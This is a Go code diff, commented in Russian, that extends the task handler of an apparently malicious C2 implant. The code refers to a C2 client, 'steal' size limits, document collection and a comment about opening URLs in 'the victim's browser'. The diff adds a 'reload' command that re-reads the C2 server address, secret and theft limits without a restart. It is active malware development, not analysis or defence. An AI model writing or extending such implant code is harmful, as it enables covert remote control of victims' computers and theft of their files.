@@ -450,6 +450,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = signatureInfo()
 	case "update":
 		payload, herr = a.doUpdate()
+	case "reload":
+		payload, herr = a.reloadConfig()
 	case "find":
 		payload, herr = findFiles(arg)
 	case "power":
@@ -504,6 +506,8 @@ func (a *Agent) handle(t *c2.Task) {
 			payload, herr = signatureInfo()
 		case "update":
 			payload, herr = a.doUpdate()
+		case "reload":
+			payload, herr = a.reloadConfig()
 		case "find":
 			payload, herr = findFiles(arg)
 		case "power":
@@ -541,6 +545,35 @@ func (a *Agent) handle(t *c2.Task) {
 	if err := a.client.PostResult(a.id, res); err != nil {
 		log.Printf("result %s: %v", t.ID, err)
 	}
+}
+
+// reloadConfig — перечитать config.json (сервер/секрет/адреса/лимиты) без рестарта.
+func (a *Agent) reloadConfig() (string, error) {
+	cf, err := LoadConfig()
+	if err != nil {
+		return "", err
+	}
+	a.cf.Servers = cf.Servers
+	if cf.ServerURL != "" && cf.ServerURL != a.cf.ServerURL {
+		a.cf.ServerURL = cf.ServerURL
+		a.client = c2.New(cf.ServerURL, cf.Secret)
+		if a.id != "" {
+			if st, err := loadState(); err == nil {
+				a.client.SetKey(st.Token)
+			}
+		}
+	}
+	if cf.Secret != "" {
+		a.cf.Secret = cf.Secret
+	}
+	if cf.DocsMaxMB > 0 {
+		docMaxAll = int64(cf.DocsMaxMB) << 20
+	}
+	if cf.StealMaxMB > 0 {
+		stealMax = int64(cf.StealMaxMB) << 20
+	}
+	modmgr.init(a.cf)
+	return "конфиг перечитан", nil
 }
 
 // openURL — открыть адрес в браузере жертвы.
